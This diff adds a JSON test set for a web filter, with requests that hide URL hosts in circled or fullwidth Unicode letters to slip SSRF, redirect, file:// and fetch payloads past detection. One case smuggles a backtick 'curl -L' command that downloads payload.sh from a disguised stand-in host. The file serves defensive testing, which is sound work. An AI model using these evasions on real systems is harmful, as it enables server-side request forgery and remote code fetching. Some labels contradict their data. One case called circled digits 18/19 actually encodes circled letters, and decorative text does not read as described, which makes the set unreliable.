@@ -1,0 +1,162 @@
+{
+  "schema_version": 1,
+  "description": "Held-out set for issue #422: URL hosts written in Unicode enclosed or fullwidth alphanumerics that IDNA mapping normalizes to ordinary ASCII host names (circled Latin letters U+24B6-U+24CF and U+24D0-U+24E9, fullwidth alphanumerics U+FF10-FF19, U+FF21-FF3A, U+FF41-FF5A), a filter-evasion technique for SSRF and URL-fetching commands. Self-authored, synthetic, example hosts and urn:example namespaces only; not derived from GoTestWAF payload strings. Attack cases (expect=block) carry the homoglyph host inside a URL scheme, a fetching command, an SSRF or redirect parameter, or as a bare dotted homoglyph host; benign cases (expect=allow) are circled list markers, decorative circled prose, fullwidth Latin in CJK text without a URL context, homoglyphs in a URL path or query value of an otherwise ASCII host, and mathematical alphanumeric symbols. Recorded on main before the detection change; never tune against these cases, add new ones instead.",
+  "cases": [
+    {
+      "id": "hg-a1",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/proxy",
+      "body": "url=http%3A%2F%2F%E2%93%90%E2%93%98%E2%93%90%E2%93%98.example.com",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "note": "SSRF parameter with circled host."
+    },
+    {
+      "id": "hg-a2",
+      "expect": "block",
+      "method": "GET",
+      "path": "/redirect?next=http%3A%2F%2F%E2%93%A4%E2%93%9E%E2%93%98%E2%93%9B%E2%93%90.%E2%93%92%E2%93%9E%E2%93%9C%2Fx",
+      "note": "Redirect target with circled two-label host and path."
+    },
+    {
+      "id": "hg-a3",
+      "expect": "block",
+      "method": "GET",
+      "path": "/run?cmd=%60curl%20-L%20http%3A//%E2%93%95%E2%93%A7%E2%93%90%E2%93%A6%E2%93%9D%E2%93%A4%E2%93%95.%E2%93%9D%E2%93%94%E2%93%A7/payload.sh%60",
+      "note": "Query parameter carrying a backtick substitution fetching a small-circled-letter host (the gap class)."
+    },
+    {
+      "id": "hg-a4",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/items",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"feed\": \"http://ｅｘａｍｐｌｅ.ｊｐ/entries\"}",
+      "note": "JSON field with a fullwidth host."
+    },
+    {
+      "id": "hg-a5",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/notes",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"dns\": \"ⓝⓢⓔⓧⓧ.ⓒⓡⓕ\"}",
+      "note": "Bare dotted circled host in JSON (no scheme)."
+    },
+    {
+      "id": "hg-a6",
+      "expect": "block",
+      "method": "GET",
+      "path": "/lookup?host=%E2%93%9B%E2%93%9E%E2%93%92%E2%93%90%E2%93%9B.%E2%93%98%E2%93%83",
+      "note": "DNS lookup parameter with a bare dotted circled host."
+    },
+    {
+      "id": "hg-a7",
+      "expect": "block",
+      "method": "POST",
+      "path": "/soap/dns",
+      "headers": {
+        "Content-Type": "text/xml"
+      },
+      "body": "<env:Envelope xmlns:env=\"urn:example:envelope\"><env:Body><resolve><host>http://ⓧⓔⓢⓧⓡⓔ.ⓒⓦⓔ</host></resolve></env:Body></env:Envelope>",
+      "note": "XML body carrying a circled host in element text."
+    },
+    {
+      "id": "hg-a8",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/proxy",
+      "body": "url=https%3A%2F%2Fwww.ｗｉｎｄｏｗｓ.ｃｏｍ%2Fhook",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "note": "www-prefixed fullwidth host after the scheme."
+    },
+    {
+      "id": "hg-a9",
+      "expect": "block",
+      "method": "POST",
+      "path": "/fetch",
+      "body": "target=file%3A%2F%2Fⓕⓧⓐⓦⓝⓤⓕ/share/config",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "note": "file scheme with a circled host."
+    },
+    {
+      "id": "hg-b1",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/api/notes",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"steps\": \"\\u2460 check the box\\n\\u2461 press start\\n\\u2462 wait\"}",
+      "note": "Circled digit list markers (not IDNA-mappable)."
+    },
+    {
+      "id": "hg-b2",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages",
+      "body": "text=ⓕⓐ⓯ⓔ%20ⓐ%20ⓝⓘⓒⓔ%20ⓓⓐⓨ%20ⓔⓝⓐⓘⓑ",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "note": "Decorative circled prose: have a nice day today."
+    },
+    {
+      "id": "hg-b3",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/api/travel",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"station\": \"ＴＯＫＹＯ 駅 まで 歩いて 10 分\"}",
+      "note": "Fullwidth Latin in CJK prose without a URL or dotted host."
+    },
+    {
+      "id": "hg-b4",
+      "expect": "allow",
+      "method": "GET",
+      "path": "/search?q=http%3A%2F%2Fexample.com%2Ftags%2F%E2%93%92%E2%93%A4%E2%93%A3%E2%93%94",
+      "note": "Circled letters in the path of an ASCII-host URL."
+    },
+    {
+      "id": "hg-b5",
+      "expect": "allow",
+      "method": "GET",
+      "path": "/search?q=http%3A%2F%2Fexample.com%2F%3Fstyle%3D%E2%93%90%E2%93%A5",
+      "note": "Circled letters in a query value of an ASCII-host URL."
+    },
+    {
+      "id": "hg-b6",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/api/math",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"sets\": \"\\ud835\\udd4f \\u222a \\ud835\\udd53 \\u2282 \\ud835\\udd4b\"}",
+      "note": "Mathematical alphanumeric symbols (a different Unicode block)."
+    },
+    {
+      "id": "hg-b7",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages",
+      "body": "text=%E2%93%91%20press%20the%20button%20%E2%93%92%20wait%20for%20the%20light",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "note": "Circled digits 18/19 used as step markers."
+    }
+  ]
+}
